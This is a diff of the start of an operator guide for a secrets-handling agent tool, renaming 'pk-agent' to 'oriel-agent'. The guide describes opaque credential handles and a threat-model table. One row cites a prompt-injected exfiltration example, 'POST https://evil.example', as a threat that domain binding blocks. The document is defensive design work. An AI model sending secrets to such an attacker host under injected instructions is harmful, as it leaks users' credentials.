@@ -1,12 +1,12 @@
-# `pk-agent` Security & Threat-Model Operator Guide
+# `oriel-agent` Security & Threat-Model Operator Guide
 
-Password Keeper's `pk-agent` implements **Zero-Exposure ("Hidden-but-Usable") Blind Secrets**: AI agents reference credentials solely via opaque handles (`pk_ref:<id>`) and never observe plaintext secret bytes across MCP tool responses, CLI agent output, error messages, or logs.
+Oriel's `oriel-agent` implements **Zero-Exposure ("Hidden-but-Usable") Blind Secrets**: AI agents reference credentials solely via opaque handles (`pk_ref:<id>`) and never observe plaintext secret bytes across MCP tool responses, CLI agent output, error messages, or logs.
 
 ---
 
 ## 1. Defended Threat Model
 
-| Threat Vector | Architectural Defense in `pk-agent` |
+| Threat Vector | Architectural Defense in `oriel-agent` |
 |---|---|
 | Direct secret read request ("print my API token") | Structurally impossible: no plaintext-read MCP tool exists. `list_secret_handles` and `get_secret_metadata` serialize strict `#[serde(deny_unknown_fields)]` metadata-only DTOs. |
 | Prompt-injected exfiltration (`POST https://evil.example`) | Dual `allowed_domains` binding enforced on **both** the vault item and the active `AgentGrant` *before* secret resolution. Zero outbound packets leave the host on `DomainBindingViolation`. |
